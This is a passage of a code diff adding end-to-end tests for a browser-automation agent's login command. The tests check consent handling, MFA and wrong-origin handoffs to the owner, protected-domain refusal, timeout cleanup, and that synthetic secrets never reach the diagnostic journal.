+      }
+
+      // 7. Explicit task-authorized RoutineConsentGrant + spawned login popup state recovery ->
+      //    authenticated, consent_accepted: true, recovered_popup: true, lingering popup closed!
+      {
+        const session = await stack.open(chrome, "login-popup-consent");
+        try {
+          const grantJson = JSON.stringify({
+            origin: auth.soloOrigin,
+            scope: "workspace_session_confirm",
+            expected_prompt_text: "Keep this browser session active",
+            button_label: "Continue",
+            decision: "allow",
+          });
+          const popupStarted = performance.now();
+          const reply = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/login-popup`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Verify popup recovery and routine consent",
+            "--routine-consent-json",
+            grantJson,
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("explicit_routine_consent_and_popup_recovery", "mocked_gate", popupStarted);
+          expect(reply).toMatchObject({
+            outcome: "authenticated",
+            autofill_used: true,
+            consent_accepted: true,
+            recovered_popup: true,
+            final_origin: auth.soloOrigin,
+            final_path: "/dashboard",
+          });
+          expect(auth.consentClicks.routine).toBe(1);
+          // Lingering popup must already be closed before session_login returned!
+          const liveTabs = await chrome.tabs();
+          expect(liveTabs.some((t) => t.url.includes("/auth/popup-"))).toBe(false);
+        } finally {
+          const owned = await stack.ownedTabs(session);
+          const closeStart = performance.now();
+          await stack.closeSession(chrome, session).catch(() => undefined);
+          if (owned.length > 0) {
+            await expectGone(owned);
+            recordLatency("login_popup_session_close", closeStart);
+          }
+        }
+      }
+
+      // 8 & 9 & 10 & 11. Mocked material/ambiguous consent, mocked MFA/OTP, wrong origin,
+      //                  protected domain, and timeout handoff + full cleanup!
+      {
+        const session = await stack.open(chrome, "login-gates");
+        try {
+          const benignGrant = JSON.stringify({
+            origin: auth.soloOrigin,
+            scope: "workspace_session_confirm",
+            expected_prompt_text: "Keep this browser session active",
+            button_label: "Continue",
+            decision: "allow",
+          });
+
+          // 8a. Material-obligation consent -> fail closed, 0 clicks!
+          const matStarted = performance.now();
+          const material = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/consent-material`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Material consent guard",
+            "--routine-consent-json",
+            benignGrant,
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("mocked_material_consent_blocked", "mocked_gate", matStarted);
+          expect(material).toMatchObject({
+            outcome: "owner_handoff_required",
+            handoff_reason: "material_consent_required",
+            consent_accepted: false,
+          });
+          expect(auth.consentClicks.material).toBe(0);
+
+          // 8b. Ambiguous consent (2 matching Continue buttons) -> fail closed, 0 clicks!
+          const ambStarted = performance.now();
+          const ambiguous = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/consent-ambiguous`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Ambiguous consent guard",
+            "--routine-consent-json",
+            benignGrant,
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("mocked_ambiguous_consent_blocked", "mocked_gate", ambStarted);
+          expect(ambiguous).toMatchObject({
+            outcome: "owner_handoff_required",
+            handoff_reason: "material_consent_required",
+            consent_accepted: false,
+          });
+          expect(auth.consentClicks.ambiguous).toBe(0);
+
+          // 9. Mocked MFA/OTP prompt -> fail closed user_presence_or_mfa_required + HandoffCard!
+          const mfaStarted = performance.now();
+          const mfa = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/mfa`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Mocked MFA handoff",
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("mocked_mfa_otp_handoff", "mocked_gate", mfaStarted);
+          expect(mfa).toMatchObject({
+            outcome: "owner_handoff_required",
+            handoff_reason: "user_presence_or_mfa_required",
+          });
+          const mfaCard = (await chrome.inExtension(
+            `chrome.scripting.executeScript({ target: { tabId: ${Number(mfa.tab_id)} }, world: "ISOLATED", func: () => document.querySelectorAll("oxi-browser-use-handoff").length }).then((r) => r[0]?.result ?? 0)`,
+          )) as number;
+          expect(mfaCard).toBe(1);
+
+          // 10a. Wrong origin redirect -> owner_handoff_required (wrong_origin)
+          const wrongOriginStarted = performance.now();
+          const wrongOrigin = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.freshOrigin,
+            "--login-url",
+            `${auth.freshOrigin}/auth/wrong-origin`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Wrong origin guard",
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("wrong_origin_handoff", "mocked_gate", wrongOriginStarted);
+          expect(wrongOrigin).toMatchObject({
+            outcome: "owner_handoff_required",
+            handoff_reason: "wrong_origin",
+          });
+
+          // 10b. Protected domain (localhost) -> Refusal::ProtectedDomain!
+          const protectedOrigin = auth.soloOrigin.replace("127.0.0.1", "localhost");
+          const protRefused = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            protectedOrigin,
+            "--login-url",
+            `${protectedOrigin}/auth/login`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Protected domain guard",
+            ...stack.targetArgs(chrome),
+          );
+          expect(isObject(protRefused.error) && protRefused.error.code).toBe("protected_domain");
+
+          // 11. Short timeout -> owner_handoff_required (login_timeout) + verified cleanup on close!
+          const timeoutStarted = performance.now();
+          const timedOut = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/slow`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--timeout-ms",
+            "1000",
+            "--purpose",
+            "Timeout guard",
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("timeout_handoff", "mocked_gate", timeoutStarted);
+          expect(timedOut).toMatchObject({
+            outcome: "owner_handoff_required",
+            handoff_reason: "login_timeout",
+          });
+
+          // 11b. Mid-login abort via session close while /auth/slow is in flight cleans up all tabs cleanly.
+          const abortLogin = stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/slow`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--timeout-ms",
+            "10000",
+            "--purpose",
+            "Mid-login abort cleanup check",
+            ...stack.targetArgs(chrome),
+          );
+          await Bun.sleep(250);
+          const ownedBeforeAbort = await stack.ownedTabs(session);
+          const closeStart = performance.now();
+          const closed = await stack.closeSession(chrome, session);
+          expect(closed.surviving_tabs).toBe(0);
+          await abortLogin.catch(() => undefined);
+          await expectGone(ownedBeforeAbort);
+          recordLatency("login_abort_session_close", closeStart);
+        } finally {
+          const owned = await stack.ownedTabs(session);
+          if (owned.length > 0) {
+            await stack.closeSession(chrome, session).catch(() => undefined);
+            await expectGone(owned);
+          }
+        }
+      }
+
+      // Confirm full local diagnostic journal captured metadata-only session_login events with 0 secrets.
+      const journal = stack.journal();
+      expect(journal).toContain('"session_login"');
+      for (const secret of [
+        "SynthSoloPass!8192",
+        "SynthSoloCookie777",
+        "NeverExposeQuerySecret",
+        "SynthBobPass!3002",
+        "SynthAlicePass!3001",
+      ]) {
+        expect(journal).not.toContain(secret);
+      }
+
+      // Personal owner tab remained untouched across all login runs, handoffs, and aborts.
+      expect((await chrome.tabs()).some((tab) => tab.id === ownerTab)).toBe(true);
+
+      console.info(`[oxi-e2e-login-latency] samples=${JSON.stringify(loginLatencies)}`);
+    } finally {
+      await chrome.selectTelemetry("off").catch(() => undefined);
+      await auth.stop();
+    }
+  }, 180_000);
 
   // Runs last: it leaves an unverified restored owner_review group behind and verifies that
   // daemon SIGKILL orphan reconciliation closes ONLY verified orphans while preserving personal
